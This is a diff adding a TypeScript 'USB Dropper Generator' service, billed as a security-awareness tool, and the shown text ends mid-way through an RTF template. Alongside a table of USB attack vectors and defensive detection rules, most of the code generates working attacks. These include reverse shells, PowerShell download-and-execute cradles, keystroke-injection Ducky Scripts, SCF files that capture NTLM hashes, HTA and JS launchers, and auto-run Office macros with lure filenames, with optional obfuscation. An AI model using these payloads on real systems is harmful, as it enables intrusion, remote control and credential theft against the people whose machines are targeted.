@@ -1,0 +1,1522 @@
+     1→/**
+     2→ * USB Dropper Generator - Attack Vector Simulator
+     3→ * SECURITI Enterprise Security Audit Platform
+     4→ * Port: 3124
+     5→ * 
+     6→ * Educational/Security Awareness Training Tool Only
+     7→ */
+     8→
+     9→const PORT = 3124;
+    10→
+    11→// ============================================================================
+    12→// TYPES & INTERFACES
+    13→// ============================================================================
+    14→
+    15→interface BadUSBRequest {
+    16→  payloadType: 'powershell' | 'cmd' | 'download_execute' | 'reverse_shell' | 'credential_harvest';
+    17→  targetPlatform: 'windows' | 'linux' | 'macos';
+    18→  command?: string;
+    19→  downloadUrl?: string;
+    20→  listenerHost?: string;
+    21→  listenerPort?: number;
+    22→  obfuscate?: boolean;
+    23→  delay?: number;
+    24→}
+    25→
+    26→interface AutorunRequest {
+    27→  attackType: 'inf' | 'scf' | 'lnk' | 'hta' | 'js';
+    28→  iconFile?: string;
+    29→  label?: string;
+    30→  command?: string;
+    31→  hidden?: boolean;
+    32→}
+    33→
+    34→interface LNKRequest {
+    35→  targetPath: string;
+    36→  arguments?: string;
+    37→  workingDirectory?: string;
+    38→  iconLocation?: string;
+    39→  showCmd?: 'normal' | 'minimized' | 'hidden';
+    40→}
+    41→
+    42→interface DocumentRequest {
+    43→  docType: 'word_macro' | 'excel_macro' | 'ppt_macro' | 'rtf_exploit' | 'pdf_js';
+    44→  macroType?: 'auto_open' | 'document_open' | 'on_close';
+    45→  payload?: string;
+    46→  templateId?: string;
+    47→}
+    48→
+    49→interface DuckyScriptRequest {
+    50→  commands: string[];
+    51→  platform?: 'windows' | 'linux' | 'macos';
+    52→  defaultDelay?: number;
+    53→}
+    54→
+    55→interface SimulationRequest {
+    56→  attackVector: string;
+    57→  targetEnvironment: 'corporate' | 'home' | 'public_kiosk' | 'air_gapped';
+    58→  userPrivileges: 'admin' | 'user' | 'guest';
+    59→  endpointProtection: string[];
+    60→  includeTimeline?: boolean;
+    61→}
+    62→
+    63→interface RiskAssessmentRequest {
+    64→  vectorType: string;
+    65→  environmentFactors: {
+    66→    usbPortRestrictions: boolean;
+    67→    endpointProtection: boolean;
+    68→    userAwarenessTraining: boolean;
+    69→    networkSegmentation: boolean;
+    70→    deviceEncryption: boolean;
+    71→  };
+    72→  attackerSkillLevel: 'novice' | 'intermediate' | 'advanced' | 'expert';
+    73→}
+    74→
+    75→// ============================================================================
+    76→// ATTACK VECTORS DATABASE
+    77→// ============================================================================
+    78→
+    79→const attackVectors = [
+    80→  {
+    81→    id: 'badusb',
+    82→    name: 'BadUSB (HID Emulation)',
+    83→    category: 'Hardware-level',
+    84→    description: 'Reprograms USB device firmware to emulate keyboard/mouse, injecting keystrokes',
+    85→    difficulty: 'Medium',
+    86→    detectionRate: 'Low (15-25%)',
+    87→    mitreTechnique: 'T1200 - Hardware Additions',
+    88→    platforms: ['Windows', 'macOS', 'Linux'],
+    89→    prerequisites: ['Teensy/Rubber Ducky device', 'Physical access'],
+    90→    indicators: ['Unrecognized HID devices', 'Rapid keystroke patterns']
+    91→  },
+    92→  {
+    93→    id: 'autorun',
+    94→    name: 'USB Autorun/Autoplay',
+    95→    category: 'Configuration-based',
+    96→    description: 'Leverages autorun.inf or similar mechanisms to execute code on insertion',
+    97→    difficulty: 'Low',
+    98→    detectionRate: 'High (60-80%)',
+    99→    mitreTechnique: 'T1091 - Replication Through Removable Media',
+   100→    platforms: ['Windows (legacy)', 'Some Linux distros'],
+   101→    prerequisites: ['Autorun enabled (older systems)', 'Removable media'],
+   102→    indicators: ['Autorun.inf files', 'Unexpected process execution from USB paths']
+   103→  },
+   104→  {
+   105→    id: 'uac_bypass',
+   106→    name: 'UAC Bypass via USB',
+   107→    category: 'Privilege Escalation',
+   108→    description: 'Uses trusted binaries and USB paths to bypass User Account Control',
+   109→    difficulty: 'High',
+   110→    detectionRate: 'Medium (40-50%)',
+   111→    mitreTechnique: 'T1548.002 - Bypass UAC',
+   112→    platforms: ['Windows'],
+   113→    prerequisites: ['Write access to USB', 'UAC not set to Always Notify'],
+   114→    indicators: ['Elevated processes from removable media', 'Suspicious COM object registration']
+   115→  },
+   116→  {
+   117→    id: 'firmware_reprogramming',
+   118→    name: 'USB Firmware Reprogramming',
+   119→    category: 'Hardware-level',
+   120→    description: 'Modifies controller firmware for persistent malicious behavior',
+   121→    difficulty: 'Very High',
+   122→    detectionRate: 'Very Low (5-10%)',
+   123→    mitreTechnique: 'T1200 - Hardware Additions',
+   124→    platforms: ['All (device-dependent)'],
+   125→    prerequisites: ['Specific hardware knowledge', 'Flashing tools'],
+   126→    indicators: ['Firmware hash changes', 'Unexpected device capabilities']
+   127→  },
+   128→  {
+   129→    id: 'charging_station',
+   130→    name: 'Charging Station Data Theft',
+   131→    category: 'Physical/Social Engineering',
+   132→    description: 'Malicious charging stations that extract data or install malware via data pins',
+   133→    difficulty: 'Medium',
+   134→    detectionRate: 'Low (20-30%)',
+   135→    mitreTechnique: 'T1200 - Hardware Additions / T1530 - Data from Local System',
+   136→    platforms: ['Mobile devices', 'Any USB-C device'],
+   137→    prerequisites: ['Compromised charger/station', 'Victim plugs in device'],
+   138→    indicators: ['Unknown USB data connections', 'Data transfer during "charging"']
+   139→  },
+   140→  {
+   141→    id: 'copy_paste_leakage',
+   142→    name: 'USB Copy-Paste Data Leakage',
+   143→    category: 'Insider Threat / Accidental',
+   144→    description: 'Automated tools that copy sensitive data when USB is inserted',
+   145→    difficulty: 'Low',
+   146→    detectionRate: 'Variable (30-70%)',
+   147→    mitreTechnique: 'T1052.001 - Exfiltration over Removable Media',
+   148→    platforms: ['All'],
+   149→    prerequisites: ['USB write access', 'Automated script'],
+   150→    indicators: ['Bulk file copy operations', 'Access to sensitive directories']
+   151→  },
+   152→  {
+   153→    id: 'lnk_attack',
+   154→    name: 'Malicious LNK Shortcut',
+   155→    category: 'Social Engineering',
+   156→    description: 'Windows shortcut files that execute hidden commands when clicked',
+   157→    difficulty: 'Low',
+   158→    detectionRate: 'Medium (45-55%)',
+   159→    mitreTechnique: 'T1566.001 - Spearphishing Attachment',
+   160→    platforms: ['Windows'],
+   161→    prerequisites: ['User clicks LNK file', 'Icon spoofing capability'],
+   162→    indicators: ['LNK with PowerShell in target', 'Double extensions']
+   163→  },
+   164→  {
+   165→    id: 'scf_attack',
+   166→    name: 'SCF File Attack',
+   167→    category: 'Credential Harvesting',
+   168→    description: 'Windows SCF files trigger authentication to attacker-controlled servers',
+   169→    difficulty: 'Low',
+   170→    detectionRate: 'Medium (50-60%)',
+   171→    mitreTechnique: 'T1110.003 - Password Spraying / T1557.001 - LLMNR/NBT-NS Poisoning',
+   172→    platforms: ['Windows'],
+   173→    prerequisites: ['Network access', 'Responder/similar tool'],
+   174→    indicators: ['.scf files on shares', 'Authentication to unknown servers']
+   175→  }
+   176→];
+   177→
+   178→// ============================================================================
+   179→// PAYLOAD TEMPLATES LIBRARY
+   180→// ============================================================================
+   181→
+   182→const payloadTemplates = [
+   183→  {
+   184→    id: 'ps_reverse_shell',
+   185→    name: 'PowerShell Reverse Shell',
+   186→    category: 'Reverse Shell',
+   187→    platform: 'windows',
+   188→    language: 'powershell',
+   189→    template: `$client = New-Object System.Net.Sockets.TCPClient('{HOST}',{PORT});$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()`,
+   190→    description: 'Establishes reverse shell connection to specified host:port'
+   191→  },
+   192→  {
+   193→    id: 'ps_download_execute',
+   194→    name: 'PowerShell Download & Execute',
+   195→    category: 'Download & Execute',
+   196→    platform: 'windows',
+   197→    language: 'powershell',
+   198→    template: `IEX (New-Object Net.WebClient).DownloadString('{URL}')`,
+   199→    description: 'Downloads and executes PowerShell script from URL'
+   200→  },
+   201→  {
+   202→    id: 'ps_meterpreter',
+   203→    name: 'Meterpreter Payload',
+   204→    category: 'Framework Payload',
+   205→    platform: 'windows',
+   206→    language: 'powershell',
+   207→    template: `$e = New-Object -ComObject WScript.Shell;$e.Run('powershell -WindowStyle Hidden -enc {ENCODED_PAYLOAD}', 0)`,
+   208→    description: 'Executes encoded Meterpreter payload silently'
+   209→  },
+   210→  {
+   211→    id: 'cmd_download_cradle',
+   212→    name: 'CMD Download Cradle',
+   213→    category: 'Download & Execute',
+   214→    platform: 'windows',
+   215→    language: 'cmd',
+   216→    template: `cmd.exe /c powershell -exec bypass -c "IEX(New-Object Net.WebClient).DownloadString('{URL}')"`,
+   217→    description: 'CMD-based download cradle invoking PowerShell'
+   218→  },
+   219→  {
+   220→    id: 'bash_reverse_shell',
+   221→    name: 'Bash Reverse Shell',
+   222→    category: 'Reverse Shell',
+   223→    platform: 'linux',
+   224→    language: 'bash',
+   225→    template: `bash -i >& /dev/tcp/{HOST}/{PORT} 0>&1`,
+   226→    description: 'Standard bash reverse shell for Linux/macOS'
+   227→  },
+   228→  {
+   229→    id: 'python_reverse_shell',
+   230→    name: 'Python Reverse Shell',
+   231→    category: 'Reverse Shell',
+   232→    platform: 'cross-platform',
+   233→    language: 'python',
+   234→    template: `python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("{HOST}",{PORT}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'`,
+   235→    description: 'Cross-platform Python reverse shell'
+   236→  },
+   237→  {
+   238→    id: 'vba_downloader',
+   239→    name: 'VBA Macro Downloader',
+   240→    category: 'Document Macro',
+   241→    platform: 'windows',
+   242→    language: 'vba',
+   243→    template: `Private Sub Document_Open()\n    Dim shell As Object\n    Set shell = CreateObject("WScript.Shell")\n    shell.Run "powershell -exec bypass -c ""IEX(New-Object Net.WebClient).DownloadString('{URL}')""", 0\nEnd Sub`,
+   244→    description: 'VBA macro that downloads and executes payload on document open'
+   245→  },
+   246→  {
+   247→    id: 'hta_powershell',
+   248→    name: 'HTA PowerShell Launcher',
+   249→    category: 'HTA Attack',
+   250→    platform: 'windows',
+   251→    language: 'html/hta',
+   252→    template: `<html>\n<head>\n<script language="VBScript">\nSet objShell = CreateObject("Wscript.Shell")\nobjShell.Run "powershell -windowstyle hidden -enc {ENCODED}"\n</script>\n</head>\n<body>\n<div style="background-color: #f0f0f0; padding: 20px; text-align: center;">\n<h3>Loading content...</h3>\n<p>Please wait while the document loads.</p>\n</div>\n</body>\n</html>`,
+   253→    description: 'HTA file that launches PowerShell payload'
+   254→  },
+   255→  {
+   256→    id: 'ducky_powershell',
+   257→    name: 'Ducky Script - PowerShell Injection',
+   258→    category: 'BadUSB/Ducky Script',
+   259→    platform: 'windows',
+   260→    language: 'ducky_script',
+   261→    template: `DELAY 1000\nGUI r\nDELAY 500\nSTRING powershell -WindowStyle Hidden -Command "{PAYLOAD}"\nENTER`,
+   262→    description: 'Ducky Script for injecting PowerShell via BadUSB'
+   263→  },
+   264→  {
+   265→    id: 'inf_autorun',
+   266→    name: 'INF Autorun Configuration',
+   267→    category: 'Autorun',
+   268→    platform: 'windows',
+   269→    language: 'inf',
+   270→    template: `[Autorun]\nopen={EXECUTABLE}\nicon={ICON}\naction={LABEL}\nshell\\open\\command={EXECUTABLE}\nuseautoplay=1`,
+   271→    description: 'Standard Windows autorun.inf configuration'
+   272→  },
+   273→  {
+   274→    id: 'lnk_powershell',
+   275→    name: 'LNK PowerShell Shortcut',
+   276→    category: 'Shortcut Attack',
+   277→    platform: 'windows',
+   278→    language: 'binary_lnk',
+   279→    template: 'powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -File "{SCRIPT_PATH}"',
+   280→    description: 'Malicious LNK shortcut targeting PowerShell'
+   281→  },
+   282→  {
+   283→    id: 'scf_credential_harvester',
+   284→    name: 'SCF Credential Harvester',
+   285→    category: 'Credential Harvesting',
+   286→    platform: 'windows',
+   287→    language: 'scf',
+   288→    template: `[Shell]\nCommand=2\nIconFile=\\\\{ATTACKER_IP}\\share\\icon.ico\n[Taskbar]\nCommand=ToggleDesktop`,
+   289→    description: 'SCF file that triggers NTLM authentication to capture hashes'
+   290→  }
+   291→];
+   292→
+   293→// ============================================================================
+   294→// DETECTION RULES DATABASE
+   295→// ============================================================================
+   296→
+   297→const detectionRules = [
+   298→  {
+   299→    ruleId: 'USB001',
+   300→    name: 'BadUSB Rapid Keystroke Detection',
+   301→    severity: 'high',
+   302→    category: 'Behavioral Analysis',
+   303→    technique: 'T1200',
+   304→    description: 'Detects abnormally rapid keystroke sequences characteristic of HID injection attacks',
+   305→    indicators: [
+   306→      'Keystroke rate > 500 characters per second',
+   307→      'Consistent timing between keystrokes (machine-like)',
+   308→      'Commands typed without human error patterns'
+   309→    ],
+   310→    detectionLogic: 'Monitor keyboard input rates and compare against human typing benchmarks',
+   311→    mitigation: 'Implement input rate limiting, require physical confirmation for admin actions',
+   312→    falsePositiveRate: '5%'
+   313→  },
+   314→  {
+   315→    ruleId: 'USB002',
+   316→    name: 'Unauthorized USB Device Connection',
+   317→    severity: 'medium',
+   318→    category: 'Device Control',
+   319→    technique: 'T1200',
+   320→    description: 'Alerts on connection of USB devices not in approved allowlist',
+   321→    indicators: [
+   322→      'New USB device VID/PID not in database',
+   323→      'Device class change after initial enumeration',
+   324→      'Multiple device class descriptors detected'
+   325→    ],
+   326→    detectionLogic: 'Compare connected device identifiers against known-good database',
+   327→    mitigation: 'USB port control software, device allowlisting, hardware locks',
+   328→    falsePositiveRate: '10%'
+   329→  },
+   330→  {
+   331→    ruleId: 'USB003',
+   332→    name: 'Autorun.inf Execution Attempt',
+   333→    severity: 'critical',
+   334→    category: 'Process Monitoring',
+   335→    technique: 'T1091',
+   336→    description: 'Detects attempts to execute programs referenced in autorun.inf files',
+   337→    indicators: [
+   338→      'Process launch from removable media root',
+   339→      'Explorer.exe reading autorun.inf then launching child process',
+   340→      'Execution of .inf/.ini parsers from USB paths'
+   341→    ],
+   342→    detectionLogic: 'Hook CreateProcess calls originating from removable storage paths',
+   343→    mitigation: 'Disable autorun completely, application whitelisting, SRP/AppLocker',
+   344→    falsePositiveRate: '2%'
+   345→  },
+   346→  {
+   347→    ruleId: 'USB004',
+   348→    name: 'LNK File with Suspicious Target',
+   349→    severity: 'high',
+   350→    category: 'File Analysis',
+   351→    technique: 'T1566.001',
+   352→    description: 'Identifies LNK shortcuts containing command execution patterns',
+   353→    indicators: [
+   354→      'Target contains powershell.exe with encoded commands',
+   355→      'Arguments exceed normal length (>200 chars)',
+   356→      'Show window set to hidden/minimized with cmd/powershell'
+   357→    ],
+   358→    detectionLogic: 'Parse LNK binary format, analyze target path and arguments fields',
+   359→    mitigation: 'Email gateway filtering, attachment sandboxing, user training',
+   360→    falsePositiveRate: '8%'
+   361→  },
+   362→  {
+   363→    ruleId: 'USB005',
+   364→    name: 'Mass File Copy to Removable Media',
+   365→    severity: 'medium',
+   366→    category: 'Data Loss Prevention',
+   367→    technique: 'T1052.001',
+   368→    description: 'Detects bulk file operations targeting USB drives',
+   369→    indicators: [
+   370→      '>50 files copied within 60 seconds',
+   371→      'Sensitive file types (.docx, .xlsx, .pdf) to USB',
+   372→      'Copy operations outside business hours'
+   373→    ],
+   374→    detectionLogic: 'Monitor file system events for mass copy operations to removable volumes',
+   375→    mitigation: 'DLP solutions, USB encryption requirements, audit logging',
+   376→    falsePositiveRate: '15%'
+   377→  },
+   378→  {
+   379→    ruleId: 'USB006',
+   380→    name: 'SCF File Authentication Trigger',
+   381→    severity: 'high',
+   382→    category: 'Network Behavior',
+   383→    technique: 'T1557.001',
+   384→    description: 'Detects NTLM authentication attempts triggered by SCF files',
+   385→    indicators: [
+   386→      'NTLM auth to non-domain SMB share',
+   387→      'Authentication immediately after file access',
+   388→      'Response to \\server\share pattern in SCF'
+   389→    ],
+   390→    detectionLogic: 'Network monitoring for NTLM challenges to external IPs, SCF file creation alerts',
+   391→    mitigation: 'Block NTLM auth to external networks, SMB signing enforcement',
+   392→    falsePositiveRate: '5%'
+   393→  },
+   394→  {
+   395→    ruleId: 'USB007',
+   396→    name: 'USB Firmware Anomaly Detection',
+   397→    severity: 'critical',
+   398→    category: 'Hardware Integrity',
+   399→    technique: 'T1200',
+   400→    description: 'Identifies USB devices with unexpected firmware signatures',
+   401→    indicators: [
+   402→      'Device firmware hash differs from manufacturer reference',
+   403→      'Reported capabilities exceed device class standard',
+   404→      'Vendor ID matches legitimate product but behavior differs'
+   405→    ],
+   406→    detectionLogic: 'Maintain firmware hash database, perform behavioral analysis on device initialization',
+   407→    mitigation: 'Use only vendor-supplied cables/devices, USB security hubs with verification',
+   408→    falsePositiveRate: '3%'
+   409→  },
+   410→  {
+   411→    ruleId: 'USB008',
+   412→    name: 'Charging Station Data Pin Activity',
+   413→    severity: 'medium',
+   414→    category: 'Physical Security',
+   415→    technique: 'T1530',
+   416→    description: 'Detects data transfer occurring through supposedly charge-only connections',
+   417→    indicators: [
+   418→      'USB data pins active on charging-only ports',
+   419→      'MTP/PTP protocol negotiation during charging',
+   420→      'ADB/debugging interface activation'
+   421→    ],
+   422→    detectionLogic: 'Monitor USB port state machines, detect unauthorized protocol negotiations',
+   423→    mitigation: 'Data-blocking chargers, USB condoms/data blockers, physical inspection',
+   424→    falsePositiveRate: '10%'
+   425→  },
+   426→  {
+   427→    ruleId: 'USB009',
+   428→    name: 'UAC Bypass via Trusted Path',
+   429→    severity: 'critical',
+   430→    category: 'Privilege Escalation',
+   431→    technique: 'T1548.002',
+   432→    description: 'Detects UAC bypass attempts using trusted-directory elevation techniques',
+   433→    indicators: [
+   434→      'Elevated process launched from user-writable system location',
+   435→      'DLL injection into trusted binary from USB path',
+   436→      'COM object hijack using USB-sourced DLL'
+   437→    ],
+   438→    detectionLogic: 'Monitor process creation for trusted-path exploitation patterns',
+   439→    mitigation: 'Always-notify UAC setting, application control policies',
+   440→    falsePositiveRate: '4%'
+   441→  },
+   442→  {
+   443→    ruleId: 'USB010',
+   444→    name: 'Document Macro from USB Source',
+   445→    severity: 'high',
+   446→    category: 'Malware Analysis',
+   447→    technique: 'T1203',
+   448→    description: 'Flags Office documents with macros opened from removable media',
+   449→    indicators: [
+   450→      '.docm/.xlsm/.pptm opened from USB drive',
+   451→      'Macro execution enabled for USB-sourced document',
+   452→      'VBA project containing download/execution patterns'
+   453→    ],
+   454→    detectionLogic: 'Integrate Office macro logging with source path tracking',
+   455→    mitigation: 'Block macros by default, sandbox document opening, email gateway scanning',
+   456→    falsePositiveRate: '12%'
+   457→  }
+   458→];
+   459→
+   460→// ============================================================================
+   461→// PAYLOAD GENERATORS
+   462→// ============================================================================
+   463→
+   464→function generateBadUSBPayload(req: BadUSBRequest): { payload: string; duckyScript: string; explanation: string } {
+   465→  let payload = '';
+   466→  let duckyScript = '';
+   467→  
+   468→  const delay = req.delay || 500;
+   469→
+   470→  switch (req.payloadType) {
+   471→    case 'powershell':
+   472→      if (req.command) {
+   473→        payload = req.command;
+   474→      } else if (req.downloadUrl) {
+   475→        payload = `powershell -WindowStyle Hidden -ExecutionPolicy Bypass -Command "IEX (New-Object Net.WebClient).DownloadString('${req.downloadUrl}')"`;
+   476→      } else if (req.listenerHost && req.listenerPort) {
+   477→        payload = generateReverseShellPayload('powershell', req.listenerHost, req.listenerPort);
+   478→      } else {
+   479→        payload = 'powershell -WindowStyle Hidden -Command "Write-Host \'Hello from BadUSB\'"';
+   480→      }
+   481→      
+   482→      duckyScript = `DELAY ${delay}
+   483→GUI r
+   484→DELAY 500
+   485→STRING ${payload}
+   486→ENTER`;
+   487→      break;
+   488→
+   489→    case 'cmd':
+   490→      payload = req.command || 'cmd.exe /c echo BadUSB Test > %TEMP%\\test.txt';
+   491→      duckyScript = `DELAY ${delay}
+   492→GUI r
+   493→DELAY 300
+   494→STRING cmd
+   495→DELAY 500
+   496→STRING ${payload}
+   497→ENTER`;
+   498→      break;
+   499→
+   500→    case 'download_execute':
+   501→      const url = req.downloadUrl || 'http://example.com/payload.ps1';
+   502→      payload = `powershell -WindowStyle Hidden -ExecutionPolicy Bypass -Command "IEX (New-Object Net.WebClient).DownloadString('${url}')"`;
+   503→      duckyScript = `DELAY ${delay}
+   504→GUI r
+   505→DELAY 400
+   506→STRING powershell -WindowStyle Hidden -ExecutionPolicy Bypass -Command "IEX (New-Object Net.WebClient).DownloadString('${url}')"
+   507→ENTER`;
+   508→      break;
+   509→
+   510→    case 'reverse_shell':
+   511→      const host = req.listenerHost || '192.168.1.100';
+   512→      const port = req.listenerPort || 4444;
+   513→      payload = generateReverseShellPayload('powershell', host, port);
+   514→      duckyScript = `DELAY ${delay}
+   515→GUI r
+   516→DELAY 400
+   517→STRING powershell -WindowStyle Hidden -Command "${payload}"
+   518→ENTER`;
+   519→      break;
+   520→
+   521→    case 'credential_harvest':
+   522→      payload = `powershell -WindowStyle Hidden -Command "$cred = Get-Credential; $cred.Password | ConvertFrom-SecureString | Out-File $env:TEMP\\creds.txt"`;
+   523→      duckyScript = `DELAY ${delay}
+   524→GUI r
+   525→DELAY 400
+   526→STRING powershell -WindowStyle Hidden -Command "$cred = Get-Credential"
+   527→ENTER`;
+   528→      break;
+   529→  }
+   530→
+   531→  if (req.obfuscate) {
+   532→    payload = obfuscatePayload(payload);
+   533→    // Update ducky script with obfuscated payload
+   534→    const lines = duckyScript.split('\n');
+   535→    for (let i = 0; i < lines.length; i++) {
+   536→      if (lines[i].startsWith('STRING ')) {
+   537→        lines[i] = 'STRING ' + payload;
+   538→      }
+   539→    }
+   540→    duckyScript = lines.join('\n');
+   541→  }
+   542→
+   543→  return {
+   544→    payload,
+   545→    duckyScript,
+   546→    explanation: generateExplanation('badusb', req.payloadType)
+   547→  };
+   548→}
+   549→
+   550→function generateReverseShellPayload(type: string, host: string, port: number): string {
+   551→  switch (type) {
+   552→    case 'powershell':
+   553→      return `$client = New-Object System.Net.Sockets.TCPClient('${host}',${port});$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()`;
+   554→    case 'bash':
+   555→      return `bash -i >& /dev/tcp/${host}/${port} 0>&1`;
+   556→    case 'python':
+   557→      return `import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("${host}",${port}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])`;
+   558→    default:
+   559→      return '';
+   560→  }
+   561→}
+   562→
+   563→function generateAutorunPayload(req: AutorunRequest): { content: string; filename: string; explanation: string } {
+   564→  let content = '';
+   565→  let filename = '';
+   566→
+   567→  switch (req.attackType) {
+   568→    case 'inf':
+   569→      filename = 'autorun.inf';
+   570→      content = `[Autorun]
+   571→open=${req.command || 'setup.exe'}
+   572→icon=${req.iconFile || 'drive.ico'}
+   573→action=${req.label || 'Open folder to view files'}
+   574→shell\\open\\command=${req.command || 'setup.exe'}
+   575→shell\\open=Open
+   576→shell\\open\\icon=${req.iconFile || 'drive.ico'}
+   577→useautoplay=1
+   578→label=${req.label || 'USB Drive'}
+   579→`;
+   580→      break;
+   581→
+   582→    case 'scf':
+   583→      filename = 'desktop.ini';
+   584→      content = `[Shell]
+   585→Command=2
+   586→IconFile=\\\\${req.command || '192.168.1.100'}\\share\\icon.ico
+   587→[Taskbar]
+   588→Command=ToggleDesktop
+   589→`;
+   590→      break;
+   591→
+   592→    case 'lnk':
+   593→      filename = 'ClickMe.lnk';
+   594→      content = generateLNKContent({
+   595→        targetPath: req.command || 'powershell.exe',
+   596→        arguments: '-WindowStyle Hidden -ExecutionPolicy Bypass -Command "Write-Host Test"',
+   597→        showCmd: 'hidden'
+   598→      });
+   599→      break;
+   600→
+   601→    case 'hta':
+   602→      filename = 'document.hta';
+   603→      content = `<html>
+   604→<head>
+   605→<HTA:APPLICATION APPLICATIONNAME="Document Viewer" ICON="document.ico" WINDOWSTATE="minimize" SHOWINTASKBAR="no" BORDER="none">
+   606→<script language="VBScript">
+   607→Sub WindowOnLoad()
+   608→    Dim objShell
+   609→    Set objShell = CreateObject("WScript.Shell")
+   610→    objShell.Run "${req.command || 'powershell -WindowStyle Hidden -Command \"Write-Host Hello\"'}", 0
+   611→    Self.Close
+   612→End Sub
+   613→WindowOnLoad
+   614→</script>
+   615→</head>
+   616→<body>
+   617→<p>Loading...</p>
+   618→</body>
+   619→</html>`;
+   620→      break;
+   621→
+   622→    case 'js':
+   623→      filename = 'update.js';
+   624→      content = `var shell = new ActiveXObject("WScript.Shell");
+   625→shell.run("${req.command || 'powershell -WindowStyle Hidden -Command \"Write-Host Hello\"'}", 0);
+   626→WScript.Quit();`;
+   627→      break;
+   628→  }
+   629→
+   630→  return {
+   631→    content,
+   632→    filename,
+   633→    explanation: generateExplanation('autorun', req.attackType)
+   634→  };
+   635→}
+   636→
+   637→function generateLNKContent(req: LNKRequest): string {
+   638→  // Simplified LNK representation (actual LNK is binary format)
+   639→  return `=== MALICIOUS LNK SHORTCUT ===
+   640→Target: ${req.targetPath}
+   641→Arguments: ${req.arguments || '(none)'}
+   642→Working Directory: ${req.workingDirectory || '%USERPROFILE%'}
+   643→Icon Location: ${req.iconLocation || '%SystemRoot%\\system32\\SHELL32.dll,13'}
+   644→Show Command: ${req.showCmd || 'normal'}
+   645→
+   646→NOTE: Actual LNK files are binary format. This is a representation.
+   647→The real LNK would contain:
+   648→- GUID: {00021401-0000-0000-c000-000000000046}
+   649→- Flags: HasLinkTargetIDList | HasLinkInfo | IsUnicode
+   650→- ShowCmd: ${req.showCmd === "hidden" ? "0 (SW_HIDE)" : "1 (SW_NORMAL)"}
+   651→- HotKey: 0x0000
+   652→- File attributes: 00000000H
+   653→`;
+   654→}
+   655→
+   656→function generateDocumentPayload(req: DocumentRequest): { content: string; filename: string; explanation: string } {
+   657→  let content = '';
+   658→  let filename = '';
+   659→
+   660→  switch (req.docType) {
+   661→    case 'word_macro':
+   662→      filename = 'Important_Document.docm';
+   663→      content = generateVBAMacro(req.macroType || 'document_open', req.payload);
+   664→      break;
+   665→
+   666→    case 'excel_macro':
+   667→      filename = 'Financial_Report.xlsm';
+   668→      content = generateExcelMacro(req.payload);
+   669→      break;
+   670→
+   671→    case 'ppt_macro':
+   672→      filename = 'Presentation.pptm';
+   673→      content = generatePPTMacro(req.payload);
+   674→      break;
+   675→
+   676→    case 'rtf_exploit':
+   677→      filename = 'Document.rtf';
+   678→      content = generateRTFTemplate();
+   679→      break;
+   680→
+   681→    case 'pdf_js':
+   682→      filename = 'Invoice.pdf';
+   683→      content = generatePDFJSContent(req.payload);
+   684→      break;
+   685→  }
+   686→
+   687→  return {
+   688→    content,
+   689→    filename,
+   690→    explanation: generateExplanation('document', req.docType)
+   691→  };
+   692→}
+   693→
+   694→function generateVBAMacro(eventType: string, customPayload?: string): string {
+   695→  const payload = customPayload || 
+   696→    'Dim shell As Object\n    Set shell = CreateObject("WScript.Shell")\n    shell.Run "powershell -WindowStyle Hidden -Command ""Write-Host \'Macro executed successfully\'"""';
+   697→
+   698→  return `'=== VBA MACRO FOR EDUCATIONAL PURPOSES ===
+   699→' This demonstrates how malicious macros work
+   700→' NEVER run untrusted macros in real documents
+   701→
+   702→Option Explicit
+   703→
+   704→Private Sub Document_${eventType.replace('_', ' ').replace(/\w\S*/g, txt => txt.charAt(0).toUpperCase() + txt.substr(1).toLowerCase()).replace(' ', '')}()
+   705→    On Error Resume Next
+   706→    
+   707→    ' Malicious payload execution
+   708→    ${payload}
+   709→    
+   710→End Sub
+   711→
+   712→' Additional evasion techniques often used:
+   713→' - String concatenation to avoid signature detection
+   714→' - Sleep/timer delays to evade sandboxes
+   715→' - Environment checks before execution
+   716→' - Base64 encoding of commands
+   717→`;
+   718→}
+   719→
+   720→function generateExcelMacro(customPayload?: string): string {
+   721→  const payload = customPayload || 'shell.Run "powershell -WindowStyle Hidden -Command ""Write-Host Excel Macro Executed"""';
+   722→  
+   723→  return `'=== EXCEL VBA MACRO ===
+   724→Private Sub Workbook_Open()
+   725→    On Error Resume Next
+   726→    Dim shell As Object
+   727→    Set shell = CreateObject("WScript.Shell")
+   728→    ${payload}, 0
+   729→End Sub
+   730→`;
+   731→}
+   732→
+   733→function generatePPTMacro(customPayload?: string): string {
+   734→  const payload = customPayload || 'shell.Run "powershell -WindowStyle Hidden -Command ""Write-Host PPT Macro Executed"""';
+   735→  
+   736→  return `'=== POWERPOINT VBA MACRO ===
+   737→Private Sub OnSlideShowPageChange()
+   738→    On Error Resume Next
+   739→    If ActivePresentation.SlideShowWindow.View.CurrentSlidePosition = 1 Then
+   740→        Dim shell As Object
+   741→        Set shell = CreateObject("WScript.Shell")
+   742→        ${payload}, 0
+   743→    End If
+   744→End Sub
+   745→`;
+   746→}
+   747→
+   748→function generateRTFTemplate(): string {
+   749→  return `{\\rtf1\\ansi\\deff0 {\\fonttbl {\\f0 Times New Roman;}}
+   750→\\f0\\fs48 
+   751→{\\*\\object\\objautlink\\objclass Package\\rsltpict\\objw100\\objh100
+   752→{\\*\\data SectionOfRTFExploitTemplate}
+   753→}
